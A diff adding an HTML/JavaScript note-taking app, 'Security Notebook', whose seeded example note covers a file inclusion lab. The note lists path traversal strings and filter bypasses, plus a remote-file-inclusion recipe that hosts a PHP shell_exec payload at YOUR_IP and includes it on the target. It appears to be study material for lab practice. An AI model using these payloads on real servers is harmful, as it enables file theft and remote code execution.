@@ -1,0 +1,444 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Security Notebook</title>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500&family=IBM+Plex+Sans:wght@400;500;600&display=swap" rel="stylesheet">
+<style>
+:root {
+  --bg: #0f1117;
+  --bg2: #161b27;
+  --bg3: #1e2535;
+  --border: rgba(255,255,255,0.08);
+  --border2: rgba(255,255,255,0.14);
+  --text: #e8eaf0;
+  --text2: #8b92a8;
+  --text3: #555d74;
+  --accent: #4f8ef7;
+  --accent2: #1a3a6e;
+  --success: #2ecc71;
+  --danger: #e05555;
+  --tag-bg: #1a3a6e;
+  --tag-text: #7ab3ff;
+  --mono: 'IBM Plex Mono', monospace;
+  --sans: 'IBM Plex Sans', sans-serif;
+}
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:var(--sans);background:var(--bg);color:var(--text);height:100vh;display:flex;flex-direction:column;overflow:hidden}
+input,textarea,button{font-family:var(--sans);font-size:13px;color:var(--text)}
+input::placeholder,textarea::placeholder{color:var(--text3)}
+input:focus,textarea:focus{outline:none}
+
+/* Header */
+.header{padding:10px 16px;border-bottom:1px solid var(--border);display:flex;align-items:center;gap:12px;background:var(--bg)}
+.header-logo{font-family:var(--mono);font-size:13px;font-weight:500;color:var(--accent);letter-spacing:0.05em}
+.header-search{flex:1;max-width:300px;position:relative}
+.header-search input{width:100%;background:var(--bg3);border:1px solid var(--border);border-radius:6px;padding:6px 10px 6px 30px;font-size:13px;color:var(--text)}
+.header-search input:focus{border-color:var(--border2)}
+.search-icon{position:absolute;left:9px;top:50%;transform:translateY(-50%);color:var(--text3);font-size:14px;pointer-events:none}
+.header-right{margin-left:auto;display:flex;align-items:center;gap:8px}
+.kbd{font-family:var(--mono);font-size:10px;background:var(--bg3);border:1px solid var(--border2);padding:2px 6px;border-radius:4px;color:var(--text2)}
+
+/* Layout */
+.app{display:flex;flex:1;overflow:hidden}
+
+/* Sidebar */
+.sidebar{width:200px;min-width:200px;border-right:1px solid var(--border);display:flex;flex-direction:column;background:var(--bg)}
+.sidebar-section-label{font-family:var(--mono);font-size:10px;color:var(--text3);padding:12px 14px 6px;letter-spacing:0.08em;text-transform:uppercase}
+.nb-item{padding:7px 14px;font-size:13px;cursor:pointer;color:var(--text2);display:flex;justify-content:space-between;align-items:center;border-left:2px solid transparent}
+.nb-item:hover{color:var(--text);background:var(--bg2)}
+.nb-item.active{color:var(--accent);border-left-color:var(--accent);background:var(--bg2)}
+.nb-item .nb-count{font-family:var(--mono);font-size:10px;color:var(--text3)}
+.nb-add{padding:8px 14px;font-size:12px;cursor:pointer;color:var(--text3);display:flex;align-items:center;gap:6px;border-top:1px solid var(--border);margin-top:auto}
+.nb-add:hover{color:var(--accent)}
+
+/* Notes list */
+.notes-panel{width:240px;min-width:240px;border-right:1px solid var(--border);display:flex;flex-direction:column;background:var(--bg2)}
+.notes-panel-header{padding:10px 12px;border-bottom:1px solid var(--border);display:flex;justify-content:space-between;align-items:center}
+.notes-panel-title{font-family:var(--mono);font-size:12px;color:var(--text2);letter-spacing:0.04em}
+.new-note-btn{width:24px;height:24px;border-radius:5px;border:1px solid var(--border2);background:transparent;cursor:pointer;color:var(--text2);font-size:16px;display:flex;align-items:center;justify-content:center;line-height:1}
+.new-note-btn:hover{color:var(--accent);border-color:var(--accent)}
+.notes-list{flex:1;overflow-y:auto}
+.notes-list::-webkit-scrollbar{width:4px}
+.notes-list::-webkit-scrollbar-track{background:transparent}
+.notes-list::-webkit-scrollbar-thumb{background:var(--border2);border-radius:2px}
+.note-item{padding:10px 12px;border-bottom:1px solid var(--border);cursor:pointer;border-left:2px solid transparent}
+.note-item:hover{background:var(--bg3)}
+.note-item.active{background:var(--bg3);border-left-color:var(--accent)}
+.note-item-title{font-size:13px;font-weight:500;color:var(--text);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.note-item-date{font-family:var(--mono);font-size:10px;color:var(--text3);margin-top:3px}
+.note-item-tags{display:flex;flex-wrap:wrap;gap:3px;margin-top:5px}
+.tag{font-size:10px;font-family:var(--mono);padding:1px 6px;border-radius:3px;background:var(--tag-bg);color:var(--tag-text)}
+.note-item-preview{font-size:11px;color:var(--text3);margin-top:4px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;line-height:1.5}
+.search-count{font-family:var(--mono);font-size:10px;color:var(--text3);padding:6px 12px;border-bottom:1px solid var(--border)}
+
+/* Editor */
+.editor{flex:1;display:flex;flex-direction:column;overflow:hidden;background:var(--bg)}
+.editor-header{padding:10px 20px;border-bottom:1px solid var(--border);display:flex;align-items:center;gap:10px}
+.title-input{flex:1;background:transparent;border:none;font-size:16px;font-weight:600;color:var(--text);letter-spacing:-0.01em}
+.tag-input-wrap{display:flex;align-items:center;gap:6px}
+.tag-input-wrap label{font-family:var(--mono);font-size:10px;color:var(--text3)}
+.tag-input{background:var(--bg3);border:1px solid var(--border);border-radius:4px;padding:4px 8px;width:180px;font-family:var(--mono);font-size:11px;color:var(--text2)}
+.tag-input:focus{border-color:var(--border2)}
+.editor-body{flex:1;overflow:hidden;position:relative}
+.editor-area{width:100%;height:100%;background:transparent;border:none;padding:20px;font-size:14px;line-height:1.8;color:var(--text);resize:none;font-family:var(--sans)}
+.editor-area::-webkit-scrollbar{width:4px}
+.editor-area::-webkit-scrollbar-thumb{background:var(--border2);border-radius:2px}
+.editor-footer{padding:8px 20px;border-top:1px solid var(--border);display:flex;align-items:center;gap:8px}
+.save-btn{padding:5px 16px;background:var(--accent);color:#fff;border:none;border-radius:5px;cursor:pointer;font-weight:500;font-size:12px}
+.save-btn:hover{opacity:0.9}
+.del-btn{padding:5px 12px;background:transparent;color:var(--danger);border:1px solid rgba(224,85,85,0.3);border-radius:5px;cursor:pointer;font-size:12px}
+.del-btn:hover{background:rgba(224,85,85,0.1)}
+.status{font-family:var(--mono);font-size:11px;margin-left:auto}
+.status.saved{color:var(--success)}
+.status.unsaved{color:var(--text3)}
+
+/* Empty state */
+.empty{flex:1;display:flex;flex-direction:column;align-items:center;justify-content:center;color:var(--text3);gap:8px}
+.empty-icon{font-size:32px;opacity:0.4}
+.empty-text{font-size:13px}
+
+/* Code blocks in preview */
+.preview-code{background:var(--bg3);border:1px solid var(--border);border-radius:5px;padding:10px 14px;font-family:var(--mono);font-size:12px;color:#a8d5a2;overflow-x:auto;margin:8px 0;white-space:pre}
+
+/* Modal */
+.modal-overlay{position:fixed;inset:0;background:rgba(0,0,0,0.6);display:flex;align-items:center;justify-content:center;z-index:100}
+.modal{background:var(--bg2);border:1px solid var(--border2);border-radius:10px;padding:20px;min-width:280px}
+.modal h3{font-size:14px;font-weight:500;margin-bottom:12px;color:var(--text)}
+.modal input{width:100%;background:var(--bg3);border:1px solid var(--border2);border-radius:5px;padding:8px 10px;color:var(--text);font-size:13px;margin-bottom:12px}
+.modal-btns{display:flex;gap:8px;justify-content:flex-end}
+.modal-btns button{padding:6px 14px;border-radius:5px;cursor:pointer;font-size:12px}
+.modal-ok{background:var(--accent);color:#fff;border:none}
+.modal-cancel{background:transparent;color:var(--text2);border:1px solid var(--border2)}
+</style>
+</head>
+<body>
+
+<div class="header">
+  <div class="header-logo">// SEC_NOTES</div>
+  <div class="header-search">
+    <span class="search-icon">⌕</span>
+    <input type="text" id="search-input" placeholder="Search notes, tags..." oninput="doSearch(this.value)">
+  </div>
+  <div class="header-right">
+    <span class="kbd">Ctrl+S</span><span style="font-size:11px;color:var(--text3)">save</span>
+  </div>
+</div>
+
+<div class="app">
+  <div class="sidebar">
+    <div class="sidebar-section-label">Notebooks</div>
+    <div id="nb-list" style="flex:1;overflow-y:auto"></div>
+    <div class="nb-add" onclick="addNotebook()">+ new notebook</div>
+  </div>
+
+  <div class="notes-panel">
+    <div class="notes-panel-header">
+      <span class="notes-panel-title" id="notes-panel-title">SELECT NOTEBOOK</span>
+      <button class="new-note-btn" onclick="newNote()" title="New note">+</button>
+    </div>
+    <div id="search-count" class="search-count" style="display:none"></div>
+    <div class="notes-list" id="notes-list"></div>
+  </div>
+
+  <div class="editor" id="editor-panel">
+    <div class="editor-header">
+      <input class="title-input" id="note-title" placeholder="Note title..." oninput="markDirty()">
+      <div class="tag-input-wrap">
+        <label>tags:</label>
+        <input class="tag-input" id="note-tags" placeholder="lfi, web, php" oninput="markDirty()">
+      </div>
+    </div>
+    <div class="editor-body">
+      <textarea class="editor-area" id="note-body" placeholder="Write your notes here...&#10;&#10;Use ``` to wrap code blocks." oninput="markDirty()"></textarea>
+    </div>
+    <div class="editor-footer">
+      <button class="save-btn" onclick="saveNote()">Save</button>
+      <button class="del-btn" onclick="deleteNote()">Delete</button>
+      <span class="status" id="status-msg"></span>
+    </div>
+  </div>
+</div>
+
+<!-- Modal -->
+<div class="modal-overlay" id="modal" style="display:none">
+  <div class="modal">
+    <h3>New notebook</h3>
+    <input type="text" id="modal-input" placeholder="Notebook name..." onkeydown="if(event.key==='Enter')modalOk()">
+    <div class="modal-btns">
+      <button class="modal-cancel" onclick="closeModal()">Cancel</button>
+      <button class="modal-ok" onclick="modalOk()">Create</button>
+    </div>
+  </div>
+</div>
+
+<script>
+const STORE_KEY = 'sec-notebook-v1';
+let state = {notebooks:[], notes:[], activeNb:null, activeNote:null, dirty:false};
+let searchMode = false;
+
+function loadFromStorage(){
+  try {
+    const raw = localStorage.getItem(STORE_KEY);
+    if(raw){
+      const d = JSON.parse(raw);
+      state.notebooks = d.notebooks||[];
+      state.notes = d.notes||[];
+    }
+  } catch(e){}
+  if(!state.notebooks.length){
+    const now = Date.now();
+    state.notebooks = [
+      {id:'nb1', name:'Web Security'},
+      {id:'nb2', name:'Network Security'},
+      {id:'nb3', name:'General'}
+    ];
+    state.notes = [{
+      id:'n1', nbId:'nb1',
+      title:'LFI & RFI — File Inclusion Lab',
+      tags:'lfi,rfi,php,path-traversal,filter-bypass',
+      body:`## Key Concepts
+
+LFI: User input passed to include() without validation allows reading arbitrary server files.
+
+Entry points — test ALL independently:
+- GET: URL parameter
+- POST: form body
+- Cookie: DevTools Storage tab
+- HTTP Headers: User-Agent, Referer, custom X- headers
+
+## Path Traversal
+../../../../etc/passwd — four ../ from /var/www/html reaches /
+
+## Filter Bypasses
+Strip ../ → use ....//
+Strip / → try %2f or double encode %252f
+.php appended → null byte %00 or /.
+GET filtered → try POST or Cookie ($_REQUEST accepts all three)
+
+## Code Example
+\`\`\`
+curl -X POST "http://TARGET/page.php" --data "file=../../../../etc/flag"
+\`\`\`
+
+## RFI = RCE
+1. Create payload: echo '<?php echo shell_exec("hostname"); ?>' > /tmp/shell.php
+2. Host it: python3 -m http.server 9999
+3. Trigger: ?file=http://YOUR_IP:9999/shell.php
+
+## Key Takeaways
+- Error messages reveal filter behavior — read them carefully
+- Filters are often inconsistently applied across input vectors
+- $_REQUEST accepts GET, POST, and Cookie — hint at unfiltered vector
+- RFI severity: reads files → executes arbitrary code
+- OWASP A03 Injection — remediate with allowlisting + realpath() validation`,
+      created:now, updated:now
+    }];
+    saveToStorage();
+  }
+  renderAll();
+}
+
+function saveToStorage(){
+  try{
+    localStorage.setItem(STORE_KEY, JSON.stringify({notebooks:state.notebooks, notes:state.notes}));
+  }catch(e){ console.warn('Storage error', e); }
+}
+
+function renderAll(){ renderNotebooks(); renderNotesList(); }
+
+function renderNotebooks(){
+  const el = document.getElementById('nb-list');
+  el.innerHTML = '';
+  state.notebooks.forEach(nb => {
+    const count = state.notes.filter(n=>n.nbId===nb.id).length;
+    const div = document.createElement('div');
+    div.className = 'nb-item' + (state.activeNb===nb.id && !searchMode ? ' active' : '');
+    div.innerHTML = `<span>${escHtml(nb.name)}</span><span class="nb-count">${count}</span>`;
+    div.onclick = () => selectNotebook(nb.id);
+    el.appendChild(div);
+  });
+}
+
+function selectNotebook(id){
+  searchMode = false;
+  state.activeNb = id;
+  state.activeNote = null;
+  document.getElementById('search-input').value = '';
+  document.getElementById('search-count').style.display = 'none';
+  const nb = state.notebooks.find(n=>n.id===id);
+  document.getElementById('notes-panel-title').textContent = nb ? nb.name.toUpperCase() : 'NOTES';
+  renderNotebooks();
+  renderNotesList();
+  clearEditor();
+}
+
+function renderNotesList(){
+  const el = document.getElementById('notes-list');
+  el.innerHTML = '';
+  let notes;
+  if(searchMode){
+    const q = document.getElementById('search-input').value.toLowerCase();
+    notes = state.notes.filter(n =>
+      n.title.toLowerCase().includes(q) ||
+      n.body.toLowerCase().includes(q) ||
+      (n.tags||'').toLowerCase().includes(q)
+    );
+    const sc = document.getElementById('search-count');
+    sc.style.display = 'block';
+    sc.textContent = `${notes.length} result${notes.length!==1?'s':''}`;
+  } else {
+    notes = state.activeNb ? state.notes.filter(n=>n.nbId===state.activeNb) : [];
+  }
+  notes.sort((a,b) => b.updated - a.updated);
+  if(!notes.length){
+    el.innerHTML = `<div style="padding:20px 12px;font-size:12px;color:var(--text3)">${state.activeNb||searchMode ? 'No notes found.' : 'Select a notebook.'}</div>`;
+    return;
+  }
+  notes.forEach(note => {
+    const div = document.createElement('div');
+    div.className = 'note-item' + (state.activeNote===note.id ? ' active' : '');
+    const tags = (note.tags||'').split(',').filter(t=>t.trim()).map(t=>`<span class="tag">${escHtml(t.trim())}</span>`).join('');
+    const preview = note.body.replace(/```[\s\S]*?```/g,'').replace(/[#*`]/g,'').trim().substring(0,80);
+    div.innerHTML = `
+      <div class="note-item-title">${escHtml(note.title||'Untitled')}</div>
+      <div class="note-item-date">${formatDate(note.updated)}</div>
+      ${tags ? `<div class="note-item-tags">${tags}</div>` : ''}
+      <div class="note-item-preview">${escHtml(preview)}...</div>
+    `;
+    div.onclick = () => openNote(note.id);
+    el.appendChild(div);
+  });
+}
+
+function openNote(id){
+  if(state.dirty && state.activeNote){
+    if(!confirm('Unsaved changes. Discard?')) return;
+  }
+  state.activeNote = id;
+  state.dirty = false;
+  const note = state.notes.find(n=>n.id===id);
+  if(!note) return;
+  document.getElementById('note-title').value = note.title||'';
+  document.getElementById('note-tags').value = note.tags||'';
+  document.getElementById('note-body').value = note.body||'';
+  setStatus('');
+  renderNotesList();
+  renderNotebooks();
+}
+
+function clearEditor(){
+  state.activeNote = null;
+  state.dirty = false;
+  document.getElementById('note-title').value = '';
+  document.getElementById('note-tags').value = '';
+  document.getElementById('note-body').value = '';
+  setStatus('');
+}
+
+function newNote(){
+  if(!state.activeNb){ alert('Select a notebook first.'); return; }
+  if(state.dirty && state.activeNote){ if(!confirm('Unsaved changes. Discard?')) return; }
+  const id = 'n' + Date.now();
+  const now = Date.now();
+  const note = {id, nbId:state.activeNb, title:'', tags:'', body:'', created:now, updated:now};
+  state.notes.unshift(note);
+  state.activeNote = id;
+  state.dirty = false;
+  document.getElementById('note-title').value = '';
+  document.getElementById('note-tags').value = '';
+  document.getElementById('note-body').value = '';
+  setStatus('New note');
+  renderNotesList();
+  renderNotebooks();
+  document.getElementById('note-title').focus();
+}
+
+function saveNote(){
+  if(!state.activeNote) return;
+  const note = state.notes.find(n=>n.id===state.activeNote);
+  if(!note) return;
+  note.title = document.getElementById('note-title').value || 'Untitled';
+  note.tags = document.getElementById('note-tags').value;
+  note.body = document.getElementById('note-body').value;
+  note.updated = Date.now();
+  state.dirty = false;
+  saveToStorage();
+  setStatus('saved', 'saved');
+  setTimeout(()=>setStatus(''), 2000);
+  renderNotesList();
+  renderNotebooks();
+}
+
+function deleteNote(){
+  if(!state.activeNote) return;
+  if(!confirm('Delete this note permanently?')) return;
+  state.notes = state.notes.filter(n=>n.id!==state.activeNote);
+  saveToStorage();
+  state.activeNote = null;
+  state.dirty = false;
+  clearEditor();
+  renderNotesList();
+  renderNotebooks();
+}
+
+function markDirty(){
+  state.dirty = true;
+  setStatus('unsaved', 'unsaved');
+}
+
+function setStatus(msg, cls=''){
+  const el = document.getElementById('status-msg');
+  el.textContent = msg;
+  el.className = 'status ' + cls;
+}
+
+function doSearch(q){
+  if(!q.trim()){
+    searchMode = false;
+    document.getElementById('search-count').style.display = 'none';
+    const nb = state.notebooks.find(n=>n.id===state.activeNb);
+    document.getElementById('notes-panel-title').textContent = nb ? nb.name.toUpperCase() : 'SELECT NOTEBOOK';
+    renderNotesList();
+    renderNotebooks();
+    return;
+  }
+  searchMode = true;
+  document.getElementById('notes-panel-title').textContent = 'SEARCH';
+  renderNotesList();
+  renderNotebooks();
+}
+
+function addNotebook(){
+  document.getElementById('modal-input').value = '';
+  document.getElementById('modal').style.display = 'flex';
+  setTimeout(()=>document.getElementById('modal-input').focus(), 50);
+}
+
+function closeModal(){
+  document.getElementById('modal').style.display = 'none';
+}
+
+function modalOk(){
+  const name = document.getElementById('modal-input').value.trim();
+  if(!name) return;
+  const nb = {id:'nb'+Date.now(), name};
+  state.notebooks.push(nb);
+  saveToStorage();
+  closeModal();
+  selectNotebook(nb.id);
+}
+
+function escHtml(s){ return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+function formatDate(ts){ return new Date(ts).toLocaleDateString('en-US',{month:'short',day:'numeric',year:'numeric'}); }
+
+document.addEventListener('keydown', e => {
+  if((e.ctrlKey||e.metaKey) && e.key==='s'){ e.preventDefault(); saveNote(); }
+  if(e.key==='Escape') closeModal();
+});
+
+loadFromStorage();
+</script>
+</body>
+</html>
